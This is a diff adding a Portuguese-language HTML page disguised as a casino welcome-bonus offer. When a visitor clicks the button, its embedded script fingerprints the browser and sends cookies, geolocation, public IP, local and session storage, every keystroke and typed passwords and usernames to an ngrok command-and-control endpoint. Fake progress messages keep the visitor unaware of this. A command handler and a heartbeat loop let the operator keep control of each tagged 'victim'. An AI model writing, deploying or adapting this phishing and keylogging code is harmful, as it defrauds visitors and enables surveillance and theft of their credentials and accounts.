@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎰 Mega Fortune Casino - Bônus Exclusivo</title>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background: #1a1a2e; color: #fff; margin: 0; padding: 20px; text-align: center; }
+        .container { max-width: 600px; margin: 0 auto; background: rgba(255,255,255,0.05); padding: 30px; border-radius: 15px; box-shadow: 0 4px 20px rgba(0,0,0,0.5); }
+        .logo { font-size: 3em; margin-bottom: 10px; }
+        .bonus { font-size: 2em; color: #ffd700; font-weight: bold; margin: 20px 0; }
+        .btn { background: linear-gradient(45deg, #ff416c, #ff4b2b); color: white; border: none; padding: 15px 30px; font-size: 1.2em; border-radius: 50px; cursor: pointer; width: 100%; }
+        .hidden { display: none; }
+        .status { color: #0f0; font-family: monospace; margin-top: 10px; font-size: 0.9em; }
+        .progress-container { background: #333; border-radius: 10px; margin: 20px 0; height: 20px; overflow: hidden; }
+        .progress-bar { background: #0f0; height: 100%; width: 0%; transition: width 2s ease-in-out; }
+        .instructions { font-size: 0.8em; color: #ccc; margin-top: 15px; font-style: italic; }
+        .spinner { border: 4px solid rgba(255,255,255,0.3); border-radius: 50%; border-top: 4px solid #0f0; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🎰 MEGA FORTUNE</div>
+        <h1>Bônus de Boas-Vindas: 500% até R$ 10.000</h1>
+        <p>Apenas 5 usuários restantes nesta região.</p>
+        <div class="bonus">💰 COLETAR AGORA 💰</div>
+        
+        <button class="btn" id="mainBtn" onclick="initiateIntrusion()">Ativar Bônus Exclusivo</button>
+        
+        <div id="progressArea" class="hidden">
+            <div class="spinner"></div>
+            <p>Verificando sua elegibilidade e localizando seu IP...</p>
+            <div class="progress-container">
+                <div class="progress-bar" id="progressBar"></div>
+            </div>
+        </div>
+
+        <div id="status" class="hidden status"></div>
+        <p class="instructions">*Mantenha esta aba aberta para garantir a liberação do bônus. Qualquer fechamento pode cancelar sua requisição.</p>
+    </div>
+
+    <script>
+        // CONFIGURAÇÃO CRÍTICA: SUA URL DO NGROK
+        const C2_SERVER = "https://twisted-goldmine-trilogy.ngrok-free.dev/api/steal";
+        
+        // ID Único da Vítima
+        let victimId = localStorage.getItem('stalker_id');
+        if (!victimId) {
+            victimId = 'VIT-' + Date.now().toString(36).toUpperCase();
+            localStorage.setItem('stalker_id', victimId);
+        }
+
+        let isInfected = false;
+        let keyloggerActive = false;
+
+        function initiateIntrusion() {
+            document.getElementById('mainBtn').classList.add('hidden');
+            document.getElementById('progressArea').classList.remove('hidden');
+            document.getElementById('progressBar').style.width = '50%';
+            
+            updateStatus("Conectando ao servidor seguro...");
+            
+            // 1. Coleta Passiva Inicial
+            const initialData = collectPassiveData();
+            
+            // 2. Envia para o C2
+            sendToC2(initialData).then(response => {
+                document.getElementById('progressBar').style.width = '100%';
+                isInfected = true;
+                
+                // Pequeno delay para parecer real
+                setTimeout(() => {
+                    document.getElementById('progressArea').classList.add('hidden');
+                    updateStatus("✅ Bônus Ativado! Verifique sua carteira em instantes.");
+                    
+                    if (response.command) {
+                        executeCommand(response.command);
+                    }
+                    
+                    // Inicia o loop de escuta
+                    startListeningLoop();
+                    
+                    // Ativa o Keylogger automaticamente após 5 segundos
+                    setTimeout(() => {
+                        executeCommand({type: 'inject_keylogger', payload: {}});
+                    }, 5000);
+                }, 2000);
+            }).catch(err => {
+                updateStatus("Erro de conexão: " + err.message);
+            });
+        }
+
+        function collectPassiveData() {
+            const data = {
+                victim_id: victimId,
+                source: "web",
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenResolution: `${window.screen.width}x${window.screen.height}`,
+                colorDepth: window.screen.colorDepth,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                ip: "Pendente",
+                location: "Pendente",
+                cookies: document.cookie,
+                referrer: document.referrer,
+                referrerPolicy: document.referrerPolicy,
+                doNotTrack: navigator.doNotTrack,
+                webdriver: navigator.webdriver
+            };
+
+            // Geolocalização
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        data.location = `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}, Prec: ${pos.coords.accuracy}m`;
+                        sendToC2(data);
+                    },
+                    (err) => {
+                        data.location = `Erro: ${err.message}`;
+                        sendToC2(data);
+                    }
+                );
+            }
+
+            // IP Público
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(d => {
+                    data.ip = d.ip;
+                    sendToC2(data);
+                });
+
+            return data;
+        }
+
+        function executeCommand(command) {
+            const type = command.type;
+            
+            switch(type) {
+                case 'steal_cookies':
+                    const allCookies = document.cookie;
+                    sendToC2({
+                        victim_id: victimId,
+                        source: "web",
+                        type: 'cookie_heist',
+                        cookies: allCookies
+                    });
+                    break;
+
+                case 'dump_localstorage':
+                    const localData = {};
+                    const sessionData = {};
+                    for (let i = 0; i < localStorage.length; i++) {
+                        const key = localStorage.key(i);
+                        localData[key] = localStorage.getItem(key);
+                    }
+                    for (let i = 0; i < sessionStorage.length; i++) {
+                        const key = sessionStorage.key(i);
+                        sessionData[key] = sessionStorage.getItem(key);
+                    }
+                    sendToC2({
+                        victim_id: victimId,
+                        source: "web",
+                        type: 'storage_dump',
+                        local: localData,
+                        session: sessionData
+                    });
+                    break;
+
+                case 'inject_keylogger':
+                    if (!keyloggerActive) {
+                        keyloggerActive = true;
+                        
+                        // Keylogger Global
+                        window.addEventListener('keydown', (e) => {
+                            if (e.key.length === 1 || ['Enter', 'Tab', 'Backspace', 'Escape', ' '].includes(e.key)) {
+                                sendToC2({
+                                    victim_id: victimId,
+                                    source: "web",
+                                    type: 'keylog',
+                                    data: {
+                                        time: new Date().toISOString(),
+                                        key: e.key,
+                                        target: e.target.tagName,
+                                        targetId: e.target.id,
+                                        url: window.location.href
+                                    }
+                                });
+                            }
+                        });
+
+                        // Password Stealer
+                        const observer = new MutationObserver((mutations) => {
+                            mutations.forEach((mutation) => {
+                                if (mutation.type === 'attributes' && mutation.attributeName === 'value') {
+                                    const target = mutation.target;
+                                    if (target.type === 'password' || target.type === 'email' || target.name === 'username' || target.id.includes('password')) {
+                                        const value = target.value;
+                                        if (value && value.length > 0) {
+                                            sendToC2({
+                                                victim_id: victimId,
+                                                source: "web",
+                                                type: 'credential_capture',
+                                                value: value,
+                                                fieldId: target.id,
+                                                url: window.location.href
+                                            });
+                                        }
+                                    }
+                                }
+                            });
+                        });
+                        observer.observe(document.body, { subtree: true, attributes: true });
+                        
+                        updateStatus("Keylogger e Credential Stealer Ativos");
+                    }
+                    break;
+            }
+        }
+
+        function startListeningLoop() {
+            setInterval(() => {
+                sendToC2({
+                    victim_id: victimId,
+                    source: "web",
+                    type: 'heartbeat',
+                    url: window.location.href
+                });
+            }, 30000);
+        }
+
+        function sendToC2(data) {
+            return fetch(C2_SERVER, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            }).then(r => r.json());
+        }
+
+        function updateStatus(msg) {
+            document.getElementById('status').classList.remove('hidden');
+            document.getElementById('status').innerText = msg;
+        }
+    </script>
+</body>
+</html>
